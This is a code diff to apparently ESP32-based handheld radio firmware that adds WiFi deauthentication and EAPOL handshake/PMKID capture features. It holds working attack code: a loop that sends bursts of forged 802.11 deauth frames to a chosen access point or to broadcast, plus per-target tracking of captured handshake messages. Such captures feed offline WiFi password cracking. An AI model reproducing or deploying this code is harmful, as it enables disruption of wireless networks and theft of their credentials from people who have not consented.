@@ -155,7 +155,8 @@ enum class Command : std::uint8_t {
   Wifi, Ble, Active, Visibility, Export, DeviceFilter, DevicePrevious,
   DeviceNext, Theme, SetTheme, KarmaEnter, KarmaLeave, KarmaPrevious,
   KarmaNext, KarmaAttack, KarmaFirst, KarmaSecond,
-  Wardrive, LoRa, Upload, WifiConnect
+  Wardrive, LoRa, Upload, WifiConnect, WifiDeauth, WifiEapolCapture,
+  WifiSelectTarget, WifiSelectClient
 };
 struct QueuedCommand {
   Command command{};
@@ -242,6 +243,43 @@ class Runtime final {
       out.loraActive = loraActive_;
       out.uploadActive = uploadActive_;
       out.batteryPercent = batteryPercent_;
+      // EAPOL / deauth state
+      const auto rs = wifiRadio_.status();
+      out.eapolCapturing = rs.eapolCapturing;
+      out.eapolDeauthActive = rs.deauthActive;
+      out.handshakesCaptured = rs.handshakesCaptured;
+      out.pmkidsCaptured = rs.pmkidsCaptured;
+      out.deauthSent = rs.deauthSent;
+      out.eapolTargetCount = eapolTargetCount_;
+      for (int i = 0; i < eapolTargetCount_ && i < 8; ++i) {
+        auto& dst = out.eapolTargets[i];
+        const auto& src = eapolTargets_[i];
+        std::snprintf(dst.bssid, sizeof(dst.bssid), "%02X:%02X:%02X:%02X:%02X:%02X",
+                      src.bssid.bytes[0], src.bssid.bytes[1], src.bssid.bytes[2],
+                      src.bssid.bytes[3], src.bssid.bytes[4], src.bssid.bytes[5]);
+        dst.channel = src.channel;
+        dst.state = static_cast<std::uint8_t>(src.state);
+        dst.pmkid = src.pmkid;
+        dst.m1 = src.m1;
+        dst.m2 = src.m2;
+        dst.m3 = src.m3;
+        dst.m4 = src.m4;
+        dst.deauthSent = src.deauthSent;
+      }
+      if (eapolHasTarget_) {
+        std::snprintf(out.eapolSelectedBssid, sizeof(out.eapolSelectedBssid),
+                      "%02X:%02X:%02X:%02X:%02X:%02X",
+                      eapolSelectedBssid_[0], eapolSelectedBssid_[1], eapolSelectedBssid_[2],
+                      eapolSelectedBssid_[3], eapolSelectedBssid_[4], eapolSelectedBssid_[5]);
+      }
+      out.eapolHasTarget = eapolHasTarget_;
+      if (eapolHasClient_) {
+        std::snprintf(out.eapolSelectedClient, sizeof(out.eapolSelectedClient),
+                      "%02X:%02X:%02X:%02X:%02X:%02X",
+                      eapolSelectedClient_[0], eapolSelectedClient_[1], eapolSelectedClient_[2],
+                      eapolSelectedClient_[3], eapolSelectedClient_[4], eapolSelectedClient_[5]);
+      }
+      out.eapolHasClient = eapolHasClient_;
       xSemaphoreGive(mutex_);
     }
     return out;
@@ -629,6 +667,58 @@ class Runtime final {
       pendingReconnectIndex_ = queued.value;
       return;
     }
+    if (cmd == Command::WifiDeauth) {
+      eapolDeauthActive_ = !eapolDeauthActive_;
+      if (eapolDeauthActive_) {
+        core::WifiDeauthConfig cfg{};
+        if (eapolHasTarget_) {
+          core::MacAddress bssid;
+          std::memcpy(bssid.bytes.data(), eapolSelectedBssid_, 6);
+          bssid.valid = true;
+          cfg.targets.push_back({bssid, {}, eapolDeauthChannel_});
+        } else if (eapolDeauthAll_) {
+          cfg.targets.push_back({{}, {}, eapolDeauthChannel_});
+        }
+        auto status = wifiRadio_.startDeauth(cfg);
+        if (!status.isOk()) message(status.error.detail.c_str());
+      } else {
+        wifiRadio_.stopDeauth();
+      }
+      return;
+    }
+    if (cmd == Command::WifiEapolCapture) {
+      if (wifiRadio_.status().eapolCapturing) {
+        wifiRadio_.stopEapolCapture();
+        eapolCapturing_ = false;
+      } else {
+        core::EapolCaptureConfig cfg{};
+        if (eapolHasTarget_) {
+          std::memcpy(cfg.target.bytes.data(), eapolSelectedBssid_, 6);
+          cfg.target.valid = true;
+        }
+        cfg.channel = eapolDeauthChannel_;
+        cfg.deauthActive = eapolDeauthActive_;
+        cfg.deauthAll = eapolDeauthAll_;
+        auto status = wifiRadio_.startEapolCapture(cfg);
+        if (!status.isOk()) {
+          message(status.error.detail.c_str());
+        } else {
+          eapolCapturing_ = true;
+        }
+      }
+      return;
+    }
+    if (cmd == Command::WifiSelectTarget) {
+      eapolHasTarget_ = true;
+      std::memcpy(eapolSelectedBssid_, queued.address.bytes.data(), 6);
+      eapolDeauthChannel_ = 1;
+      return;
+    }
+    if (cmd == Command::WifiSelectClient) {
+      eapolHasClient_ = true;
+      std::memcpy(eapolSelectedClient_, queued.address.bytes.data(), 6);
+      return;
+    }
     auto state = snapshot();
     if (cmd == Command::Wifi) {
       state.wifiEnabled = !state.wifiEnabled;
@@ -687,6 +777,41 @@ class Runtime final {
           view_.wifiRssi = ap.rssiDbm;
           view_.hasWifiSignal = true;
           lastWifiAddress_ = ap.bssid;
+        }
+        xSemaphoreGive(mutex_);
+      }
+    }
+    if (event.kind == RadioEvent::Kind::WifiEapol) {
+      // Update per-target EAPOL handshake state machine.
+      const int msgNum = event.data[0];
+      if (msgNum < 1 || msgNum > 4) return;
+      const auto& bssid = address;
+      if (xSemaphoreTake(mutex_, pdMS_TO_TICKS(20)) == pdTRUE) {
+        // Find or create target entry.
+        EapolTargetState* target = nullptr;
+        for (int i = 0; i < eapolTargetCount_; ++i) {
+          if (eapolTargets_[i].bssid == bssid) { target = &eapolTargets_[i]; break; }
+        }
+        if (target == nullptr && eapolTargetCount_ < 8) {
+          target = &eapolTargets_[eapolTargetCount_++];
+          target->bssid = bssid;
+          target->channel = event.channel;
+          target->state = core::EapolHandshakeState::None;
+          target->pmkid = false;
+          target->m1 = target->m2 = target->m3 = target->m4 = 0;
+          target->deauthSent = 0;
+          std::memset(target->ssid, 0, sizeof(target->ssid));
+        }
+        if (target != nullptr) {
+          switch (msgNum) {
+            case 1: target->m1++; target->state = core::EapolHandshakeState::M1Seen; break;
+            case 2: target->m2++; target->state = core::EapolHandshakeState::M2Seen; break;
+            case 3: target->m3++; target->state = core::EapolHandshakeState::M3Seen; break;
+            case 4: target->m4++; target->state = core::EapolHandshakeState::M4Seen; break;
+          }
+          if (target->state == core::EapolHandshakeState::M4Seen) {
+            target->state = core::EapolHandshakeState::Complete;
+          }
         }
         xSemaphoreGive(mutex_);
       }
@@ -813,6 +938,22 @@ class Runtime final {
           pendingReconnectIndex_ = -1;
         }
       }
+      // --- EAPOL deauth burst transmission ---------------------------------
+      if (eapolDeauthActive_ && xTaskGetTickCount() >= eapolDeauthNextTick_) {
+        std::uint8_t srcMac[6];
+        esp_wifi_get_mac(WIFI_IF_STA, srcMac);
+        std::uint8_t frame[26];
+        const TickType_t now = xTaskGetTickCount();
+        eapolDeauthNextTick_ = now + pdMS_TO_TICKS(100);
+        // Send deauth burst to selected target or broadcast on channel.
+        std::uint8_t bcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+        const std::uint8_t* targetBssid =
+            eapolHasTarget_ ? eapolSelectedBssid_ : bcast;
+        for (int i = 0; i < 5; ++i) {
+          wifiRadio_.fillDeauthFrame(frame, targetBssid, srcMac);
+          esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), false);
+        }
+      }
       if (wifi_.status().started && xTaskGetTickCount() - lastScan >= pdMS_TO_TICKS(15000)) {
         const auto status = wifiRadio_.poll();
         if (!status.isOk()) message(status.error.detail.c_str());
@@ -867,6 +1008,30 @@ class Runtime final {
   bool uploadActive_{false};
   std::int8_t pendingReconnectIndex_{-1};
   TickType_t reconnectRetryTick_{0};
+  // EAPOL / deauth capture state
+  core::EapolCaptureConfig eapolConfig_{};
+  bool eapolCapturing_{false};
+  bool eapolDeauthActive_{false};
+  bool eapolDeauthAll_{false};
+  std::uint8_t eapolDeauthChannel_{1};
+  TickType_t eapolDeauthNextTick_{0};
+  std::uint8_t eapolSelectedBssid_[6]{};
+  bool eapolHasTarget_{false};
+  std::uint8_t eapolSelectedClient_[6]{};
+  bool eapolHasClient_{false};
+  struct EapolTargetState {
+    core::MacAddress bssid{};
+    core::EapolHandshakeState state{core::EapolHandshakeState::None};
+    bool pmkid{false};
+    std::uint32_t m1{0}, m2{0}, m3{0}, m4{0};
+    std::uint32_t deauthSent{0};
+    std::uint8_t channel{0};
+    char ssid[33]{};
+  };
+  EapolTargetState eapolTargets_[8];
+  std::uint8_t eapolTargetCount_{0};
+  std::uint8_t eapolClientCount_{0};
+  core::MacAddress eapolClients_[8];
   std::uint8_t batteryPercent_{255};
 };
 
@@ -1248,7 +1413,7 @@ extern "C" void app_main(void) {
           case ui::Action::WardriveHistory: uiState.wardriveTab = 2; break;
           case ui::Action::WifiDiscover: uiState.wifiTab = 0; break;
           case ui::Action::WifiChannels: uiState.wifiTab = 1; break;
-          case ui::Action::WifiReconnect: uiState.wifiTab = 2; break;
+          case ui::Action::WifiEapol: uiState.wifiTab = 2; break;
           case ui::Action::WifiTools: uiState.wifiTab = 3; break;
           case ui::Action::BleNearby: uiState.bleTab = 0; break;
           case ui::Action::BleSignals: uiState.bleTab = 1; break;
@@ -1444,6 +1609,24 @@ extern "C" void app_main(void) {
             uiState.confirmReconnect = false;
             uiState.reconnectTargetIndex = -1;
             uiState.reconnectStatus[0] = '\0';
+            break;
+          }
+          case ui::Action::ConfirmDeauth: {
+            uiState.confirmDeauth = false;
+            runtime.send(app::Command::WifiDeauth);
+            break;
+          }
+          case ui::Action::CancelDeauth: {
+            uiState.confirmDeauth = false;
+            break;
+          }
+          case ui::Action::ConfirmEapolCapture: {
+            uiState.confirmEapolCapture = false;
+            runtime.send(app::Command::WifiEapolCapture);
+            break;
+          }
+          case ui::Action::CancelEapolCapture: {
+            uiState.confirmEapolCapture = false;
             break;
           }
           case ui::Action::GoingPublic: uiState.confirmGoingPublic = true; break;
